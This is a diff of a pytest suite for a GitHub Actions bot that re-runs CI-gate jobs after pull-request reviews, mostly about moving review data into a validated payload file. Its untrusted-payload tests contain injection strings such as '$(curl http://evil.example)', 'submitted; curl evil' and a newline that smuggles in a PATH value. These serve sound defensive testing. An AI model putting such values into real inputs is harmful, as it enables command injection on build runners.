@@ -21,6 +21,34 @@ import yaml
 # prefix filter under test, so use a neutral one here.
 IGNORED_LABEL_RUN_TITLE = "E2E (ignored label): some-unrelated-label"
 
+# A full 40-hex commit SHA, like the workflow_run event's head_sha the bot
+# passes as the trusted HEAD_SHA.
+SHA = "abc123" + "0" * 34
+
+# The relay's payload file in the exact 7-field shape pr_refresh_ci_gate.yaml
+# ships. Kept complete so the legacy artifact contract stays pinned even
+# though the script now consumes only three of the fields.
+DEFAULT_PAYLOAD = {
+    "head_sha": SHA,
+    "review_state": "approved",
+    "review_action": "submitted",
+    "reviewer": "alice",
+    "pr_number": "1",
+    "pr_author": "yangqi",
+    "base_ref": "main",
+}
+
+
+def write_payload(tmp_path, monkeypatch, payload=None, **overrides):
+    """(Re-)write the payload file. The fixture ships the default shape;
+    individual tests override single fields (or replace the whole payload)."""
+    data = dict(DEFAULT_PAYLOAD if payload is None else payload)
+    data.update(overrides)
+    path = tmp_path / "payload.json"
+    path.write_text(json.dumps(data), encoding="utf-8")
+    monkeypatch.setenv("PAYLOAD_FILE", str(path))
+    return path
+
 
 class _Response:
     """Minimal context-manager response for the urllib call sites."""
@@ -56,7 +84,10 @@ class _FakeGitHub:
         post_status=None,
         files=None,
         codeowners="/vllm_ascend/quantization @alice\n",
-        head_sha="abc123",
+        head_sha=SHA,
+        matching_prs=(1,),
+        pr_author="yangqi",
+        base_ref="main",
         contents_status=None,
     ):
         self.runs = list(runs)
@@ -65,6 +96,9 @@ class _FakeGitHub:
         self.files = files if files is not None else ["vllm_ascend/quantization/moe.py"]
         self.codeowners = codeowners
         self.head_sha = head_sha
+        self.matching_prs = matching_prs
+        self.pr_author = pr_author
+        self.base_ref = base_ref
         self.contents_status = contents_status
         self.posts = []
 
@@ -83,6 +117,22 @@ class _FakeGitHub:
 
         def urlopen(req, **_kw):
             url = req if isinstance(req, str) else req.full_url
+            if url == "https://api.github.com/graphql":
+                variables = json.loads(req.data)["variables"]
+                page = int(variables.pop("after", "0"))
+                assert variables == {"owner": "o", "repo": "r", "branch": "fix/feature"}
+                nodes = [
+                    {
+                        "number": number,
+                        "headRefOid": fake.head_sha,
+                        "author": {"login": fake.pr_author},
+                        "baseRefName": fake.base_ref,
+                    }
+                    for number in fake.matching_prs[page : page + 1]
+                ]
+                info = {"hasNextPage": len(fake.matching_prs) > page + 1, "endCursor": str(page + 1)}
+                pulls = {"nodes": nodes, "pageInfo": info}
+                return fake._respond({"data": {"repository": {"pullRequests": pulls}}})
             if not isinstance(req, str) and req.get_method() == "POST":
                 kind = fake._kind(url)
                 fake.posts.append((kind, url))
@@ -102,8 +152,6 @@ class _FakeGitHub:
                 return fake._respond({"content": payload})
             if "/pulls/1/files" in url:
                 return fake._respond([{"filename": path} for path in fake.files])
-            if "/pulls/1" in url:
-                return fake._respond({"head": {"sha": fake.head_sha}})
             return fake._respond({})
 
         monkeypatch.setattr(urllib.request, "urlopen", urlopen)
@@ -111,22 +159,21 @@ class _FakeGitHub:
 
 @pytest.fixture
 def rerun_env(monkeypatch, tmp_path):
-    # REVIEW_STATE/REVIEW_ACTION use the real event payload casing (lowercase)
-    # on purpose: main() must normalize before comparing against the
-    # uppercase REST API states.
+    # Only GitHub-generated context arrives as environment variables now:
+    # the head SHA and branch of the triggering run. Everything review-
+    # related travels in the payload file (see write_payload).
     for key, value in [
         ("GITHUB_REPOSITORY", "o/r"),
-        ("HEAD_SHA", "abc123"),
+        ("HEAD_SHA", SHA),
+        ("HEAD_BRANCH", "fix/feature"),
         ("GH_TOKEN", "t0ken"),
-        ("REVIEW_STATE", "approved"),
-        ("REVIEW_ACTION", "submitted"),
-        ("REVIEWER", "alice"),
-        ("PR_NUMBER", "1"),
-        ("PR_AUTHOR", "yangqi"),
-        ("BASE_REF", "main"),
     ]:
         monkeypatch.setenv(key, value)
     monkeypatch.setenv("RUNNER_TEMP", str(tmp_path))
+    # Payload review_state/review_action use the real event payload casing
+    # (lowercase) on purpose: main() must normalize before comparing against
+    # the uppercase REST API states.
+    write_payload(tmp_path, monkeypatch)
     return tmp_path
 
 
@@ -159,7 +206,7 @@ def run(conclusion="failure", run_id=100, status="completed"):
         "status": status,
         "conclusion": conclusion,
         "created_at": "2026-11-17T00:00:00Z",
-        "head_sha": "abc123",
+        "head_sha": SHA,
         "jobs_url": f"https://api.github.com/repos/o/r/actions/runs/{run_id}/jobs",
     }
 
@@ -254,7 +301,7 @@ class TestApprovedReview:
     def test_mixed_case_review_state_is_normalized(self, rerun_env, monkeypatch):
         # Real payloads are lowercase ("approved"); the script must normalize
         # before comparing against the uppercase REST API states.
-        monkeypatch.setenv("REVIEW_STATE", "Approved")
+        write_payload(rerun_env, monkeypatch, review_state="Approved")
         fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
         fake.install(monkeypatch)
         assert rerun.main() == 0
@@ -312,9 +359,12 @@ class TestApprovedReview:
         assert rerun.main() == 0
 
     def test_rerun_api_error_fails(self, rerun_env, monkeypatch):
+        outputs = rerun_env / "outputs"
+        monkeypatch.setenv("GITHUB_OUTPUT", str(outputs))
         fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()}, post_status={"failed-jobs": 500})
         fake.install(monkeypatch)
         assert_refused(rerun_env, rerun.main(), "Re-run it manually")
+        assert "needs_comment=true" in outputs.read_text()
 
     def test_no_run_is_a_notice_not_a_failure(self, rerun_env, monkeypatch, capsys):
         # Review on a commit pushed without /run: expected flow, not a
@@ -342,13 +392,18 @@ class TestApprovedReview:
         content = outputs.read_text(encoding="utf-8")
         assert "needs_comment=true" in content
         assert "gate_verdict=no-ci" in content
+        # The identifying facts the workflow's Package gate result step
+        # needs, emitted from the trusted event context (never from the
+        # payload).
+        assert "pr_number=1" in content
+        assert f"head_sha={SHA}" in content
 
 
 class TestVetoReview:
     def test_changes_requested_on_green_run_reruns_owner_job(self, rerun_env, monkeypatch):
         # A veto after everything went green must re-arm the gate: re-run the
         # owner job (plus its ci-gate dependent) without touching UT/E2E.
-        monkeypatch.setenv("REVIEW_STATE", "CHANGES_REQUESTED")
+        write_payload(rerun_env, monkeypatch, review_state="CHANGES_REQUESTED")
         jobs = green_jobs() + [job("ci-gate", "success")]
         fake = _FakeGitHub(runs=[run(conclusion="success")], jobs_by_run={100: jobs})
         fake.install(monkeypatch)
@@ -356,7 +411,7 @@ class TestVetoReview:
         assert [kind for kind, _ in fake.posts] == ["job-rerun"]
 
     def test_job_rerun_failure_falls_back_to_full_rerun(self, rerun_env, monkeypatch):
-        monkeypatch.setenv("REVIEW_STATE", "CHANGES_REQUESTED")
+        write_payload(rerun_env, monkeypatch, review_state="CHANGES_REQUESTED")
         jobs = green_jobs() + [job("ci-gate", "success")]
         fake = _FakeGitHub(runs=[run(conclusion="success")], jobs_by_run={100: jobs}, post_status={"job-rerun": 422})
         fake.install(monkeypatch)
@@ -364,8 +419,7 @@ class TestVetoReview:
         assert [kind for kind, _ in fake.posts] == ["job-rerun", "run-rerun"]
 
     def test_dismissed_review_reruns_owner_job(self, rerun_env, monkeypatch):
-        monkeypatch.setenv("REVIEW_ACTION", "dismissed")
-        monkeypatch.setenv("REVIEW_STATE", "APPROVED")
+        write_payload(rerun_env, monkeypatch, review_action="dismissed", review_state="APPROVED")
         jobs = green_jobs() + [job("ci-gate", "success")]
         fake = _FakeGitHub(runs=[run(conclusion="success")], jobs_by_run={100: jobs})
         fake.install(monkeypatch)
@@ -373,7 +427,7 @@ class TestVetoReview:
         assert [kind for kind, _ in fake.posts] == ["job-rerun"]
 
     def test_changes_requested_on_failed_run_reruns_failed_jobs(self, rerun_env, monkeypatch):
-        monkeypatch.setenv("REVIEW_STATE", "CHANGES_REQUESTED")
+        write_payload(rerun_env, monkeypatch, review_state="CHANGES_REQUESTED")
         fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
         fake.install(monkeypatch)
         assert rerun.main() == 0
@@ -384,7 +438,7 @@ class TestOwnershipFilter:
     def test_non_owner_review_is_noop(self, rerun_env, monkeypatch):
         # Reviews from people outside the changed files' owner pool can never
         # move the gate; widely-commented PRs must not churn the rerun.
-        monkeypatch.setenv("REVIEWER", "randomguy")
+        write_payload(rerun_env, monkeypatch, reviewer="randomguy")
         fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
         fake.install(monkeypatch)
         assert rerun.main() == 0
@@ -392,9 +446,9 @@ class TestOwnershipFilter:
 
     def test_author_review_is_noop_even_when_author_is_owner(self, rerun_env, monkeypatch):
         # The gate never counts the PR author's own review, so theirs must
-        # not fire a re-run even when they own the files.
-        monkeypatch.setenv("PR_AUTHOR", "yangqi")
-        monkeypatch.setenv("REVIEWER", "yangqi")
+        # not fire a re-run even when they own the files. The author comes
+        # from the API (the fake's PR user login), not from the payload.
+        write_payload(rerun_env, monkeypatch, reviewer="yangqi", pr_author="innocent-bystander")
         fake = _FakeGitHub(
             runs=[run()],
             jobs_by_run={100: owner_blocked_jobs()},
@@ -415,7 +469,7 @@ class TestOwnershipFilter:
     def test_push_while_waiting_skips_rerun(self, rerun_env, monkeypatch):
         # A push that lands while waiting re-runs everything on the new head;
         # re-running the stale head would only churn runners.
-        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()}, head_sha="newsha")
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()}, head_sha="b" * 40)
         fake.install(monkeypatch)
         assert rerun.main() == 0
         assert fake.posts == []
@@ -423,7 +477,7 @@ class TestOwnershipFilter:
 
 class TestNoopsAndErrors:
     def test_commented_review_is_noop(self, rerun_env, monkeypatch):
-        monkeypatch.setenv("REVIEW_STATE", "COMMENTED")
+        write_payload(rerun_env, monkeypatch, review_state="COMMENTED")
         fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
         fake.install(monkeypatch)
         assert rerun.main() == 0
@@ -485,3 +539,212 @@ class TestHelpers:
         # A run without a ci-gate job (e.g. an older workflow shape) must
         # never be re-run blindly.
         assert rerun.owner_gate_blocked(green_jobs()) is False
+
+
+class TestPrResolution:
+    @pytest.mark.parametrize("number", ["1", 1])
+    def test_review_on_fork_branch_reruns_gate(self, rerun_env, monkeypatch, number):
+        write_payload(rerun_env, monkeypatch, pr_number=number)
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert [kind for kind, _ in fake.posts] == ["failed-jobs"]
+
+    @pytest.mark.parametrize("matches", [(), (1, 2)])
+    def test_no_unique_open_pr_skips_rerun(self, rerun_env, monkeypatch, matches):
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()}, matching_prs=matches)
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+
+    def test_review_file_survives_checkout(self):
+        path = Path(__file__).resolve().parents[2] / "bot_ci_gate_refresh.yaml"
+        steps = yaml.safe_load(path.read_text())["jobs"]["rerun-gate-jobs"]["steps"]
+        download = next(step for step in steps if "download-artifact" in step.get("uses", ""))
+        rerun_step = next(step for step in steps if step.get("id") == "rerun")
+        directory = download["with"]["path"]
+        assert directory.startswith("${{ runner.temp }}/")
+        assert rerun_step["env"]["PAYLOAD_FILE"] == f"{directory}/payload.json"
+
+    def test_unresolvable_pr_number_fails_closed(self, monkeypatch, tmp_path, capsys):
+        monkeypatch.setenv("GITHUB_REPOSITORY", "o/r")
+        monkeypatch.setenv("GH_TOKEN", "t0ken")
+        monkeypatch.setenv("HEAD_SHA", SHA)
+        monkeypatch.setenv("HEAD_BRANCH", "not-a-pull-ref")
+        monkeypatch.setenv("RUNNER_TEMP", str(tmp_path))
+
+        def not_found(_req, **_kw):
+            raise urllib.error.HTTPError("url", 404, "not found", None, None)
+
+        monkeypatch.setattr(urllib.request, "urlopen", not_found)
+        assert rerun.main() == 1
+        assert "::error::" in capsys.readouterr().out
+
+    def test_malformed_event_head_sha_fails_closed(self, monkeypatch, tmp_path, capsys):
+        # Not a full 40-hex SHA: trusted input is broken, which is infra
+        # breakage.
+        monkeypatch.setenv("GITHUB_REPOSITORY", "o/r")
+        monkeypatch.setenv("GH_TOKEN", "t0ken")
+        monkeypatch.setenv("HEAD_SHA", "abc123")
+        monkeypatch.setenv("HEAD_BRANCH", "fix/feature")
+        monkeypatch.setenv("RUNNER_TEMP", str(tmp_path))
+        assert rerun.main() == 1
+        assert "::error::" in capsys.readouterr().out
+
+
+class TestUntrustedPayload:
+    """Every payload validation refusal must end as a green no-op: an
+    unclassifiable review fires no re-run."""
+
+    @pytest.mark.parametrize(
+        "field,value",
+        [
+            # A login value containing a newline.
+            ("reviewer", "alice\nPATH=/tmp/evil"),
+            ("reviewer", "alice evil"),
+            ("reviewer", "$(curl http://evil.example)"),
+            ("reviewer", "a" * 40),
+            ("reviewer", ""),
+            ("review_state", "hacked"),
+            ("review_state", ""),
+            ("review_action", "submitted; curl evil"),
+            ("review_action", ""),
+        ],
+    )
+    def test_invalid_field_is_a_green_noop(self, rerun_env, monkeypatch, field, value, capsys):
+        write_payload(rerun_env, monkeypatch, **{field: value})
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+        assert "::notice::" in capsys.readouterr().out
+
+    def test_missing_payload_file_is_a_green_noop(self, rerun_env, monkeypatch, capsys):
+        monkeypatch.setenv("PAYLOAD_FILE", str(rerun_env / "absent" / "payload.json"))
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+        assert "::notice::" in capsys.readouterr().out
+
+    def test_oversized_payload_is_a_green_noop(self, rerun_env, monkeypatch):
+        # A fork PR controls the relay that uploads this artifact; without a
+        # cap the parse could exhaust the small shared runner's memory.
+        path = rerun_env / "payload.json"
+        path.write_text("{" + "a" * 70000, encoding="utf-8")
+        monkeypatch.setenv("PAYLOAD_FILE", str(path))
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+
+    @pytest.mark.parametrize(
+        "raw",
+        [
+            "{not json",  # invalid JSON
+            "[]",  # not an object
+        ],
+    )
+    def test_unparsable_payload_is_a_green_noop(self, rerun_env, monkeypatch, raw):
+        path = rerun_env / "payload.json"
+        path.write_text(raw, encoding="utf-8")
+        monkeypatch.setenv("PAYLOAD_FILE", str(path))
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+
+    def test_payload_for_another_commit_is_skipped(self, rerun_env, monkeypatch):
+        # Cross-checked against the trusted workflow_run event context.
+        write_payload(rerun_env, monkeypatch, head_sha="b" * 40)
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+
+    def test_payload_for_another_pr_is_skipped(self, rerun_env, monkeypatch):
+        write_payload(rerun_env, monkeypatch, pr_number=42)
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+
+    def test_payload_with_boolean_pr_number_is_skipped(self, rerun_env, monkeypatch):
+        # JSON true compares equal to 1 in Python; the type check must
+        # reject it before the value comparison.
+        write_payload(rerun_env, monkeypatch, pr_number=True)
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert fake.posts == []
+
+    def test_unknown_payload_keys_are_ignored(self, rerun_env, monkeypatch):
+        # Forward compatibility: fields the script does not consume must not
+        # matter either way.
+        write_payload(rerun_env, monkeypatch, unexpected={"nested": "junk"})
+        fake = _FakeGitHub(runs=[run()], jobs_by_run={100: owner_blocked_jobs()})
+        fake.install(monkeypatch)
+        assert rerun.main() == 0
+        assert [kind for kind, _ in fake.posts] == ["failed-jobs"]
+
+
+class TestGateComment:
+    @pytest.mark.parametrize(
+        "workflow,associated,override,expected",
+        [
+            ("E2E", [], {}, "ci-gate failed"),
+            ("E2E", [{"number": 1}], {}, "ci-gate failed"),
+            ("E2E", [{"number": 2}], {}, None),
+            ("E2E", [], {"pr": 2}, None),
+            ("E2E", [], {"head_sha": "b" * 40}, None),
+            ("CI Gate Refresh", [], {}, "review-triggered ci-gate retrigger failed"),
+            ("CI Gate Refresh", [], {"head_sha": "b" * 40}, None),
+        ],
+    )
+    def test_failure_comment(self, monkeypatch, tmp_path, workflow, associated, override, expected):
+        refresh = workflow == "CI Gate Refresh"
+        trigger = {
+            "id": 100,
+            "name": workflow,
+            "path": ".github/workflows/" + ("bot_ci_gate_refresh.yaml" if refresh else "pr_test.yaml"),
+            "event": "workflow_run" if refresh else "pull_request",
+            "head_repository": {"id": 10 if refresh else 11},
+            "head_branch": "main" if refresh else "fix/feature",
+            "head_sha": "c" * 40 if refresh else SHA,
+            "pull_requests": associated,
+        }
+        monkeypatch.chdir(tmp_path)
+        event = tmp_path / "event.json"
+        event.write_text(json.dumps({"workflow_run": trigger, "repository": {"id": 10}}))
+        monkeypatch.setenv("GITHUB_EVENT_PATH", str(event))
+        monkeypatch.setenv("GITHUB_REPOSITORY", "o/r")
+        monkeypatch.setenv("GH_TOKEN", "dummy")
+        monkeypatch.setenv("RUN_URL", "https://github.com/o/r/actions/runs/100")
+        result = {"pr": 1, "head_sha": SHA, "conclusion": "failure", "reason": "Missing approval", **override}
+        (tmp_path / "result").mkdir()
+        (tmp_path / "result/ci-gate-result.json").write_text(json.dumps(result))
+        posts = []
+
+        def urlopen(request, **kwargs):
+            if "/pulls/" in request.full_url:
+                number = int(request.full_url.rsplit("/", 1)[1])
+                head = {"sha": SHA, "ref": "fix/feature", "repo": {"id": 10 + number}}
+                return _Response(json.dumps({"number": number, "state": "open", "head": head}).encode())
+            if request.get_method() == "POST":
+                assert request.full_url == "https://api.github.com/repos/o/r/issues/1/comments"
+                posts.append(json.loads(request.data)["body"])
+            return _Response(b"[]")
+
+        monkeypatch.setattr(urllib.request, "urlopen", urlopen)
+        path = Path(__file__).resolve().parents[2] / "bot_ci_gate_comment.yaml"
+        steps = yaml.safe_load(path.read_text())["jobs"]["comment"]["steps"]
+        script = next(step["run"] for step in steps if "run" in step)
+        try:
+            exec(compile(script.split("<<'PY'\n")[1].rsplit("\nPY", 1)[0], str(path), "exec"), {})
+        except SystemExit as error:
+            assert error.code == 0
+        if expected is None:
+            assert not posts
+        else:
+            assert len(posts) == 1
+            assert expected in posts[0] and result["reason"] in posts[0]
